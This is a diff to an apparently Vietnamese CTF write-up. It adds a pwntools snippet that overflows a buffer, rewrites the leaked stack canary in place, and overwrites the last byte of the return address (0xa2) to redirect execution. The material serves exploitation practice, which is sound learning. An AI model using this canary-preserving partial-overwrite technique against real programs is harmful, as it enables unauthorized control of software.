@@ -1206,6 +1206,16 @@ Cũng như bài A Gift for AT23 thì cần phải thay đổi byte cuối của 
 
 <img width="937" height="202" alt="Screenshot 2026-12-28 094750" src="https://github.com/user-attachments/assets/579a69dd-e1a0-4b6c-b80e-8f37c0ff1729" />
 
+Ghi đè byte cuối main:
+
+```py
+payload=b'\x00'*0x18
+payload+=p64(canary)
+payload+=b'\x00'*0x8
+payload+=b'\xa2'
+p.sendafter(b'>',payload)
+```
+
 <img width="775" height="177" alt="Screenshot 2026-12-28 094815" src="https://github.com/user-attachments/assets/a7db81db-9a63-476d-904a-e348f2f8bbe4" />
 
 
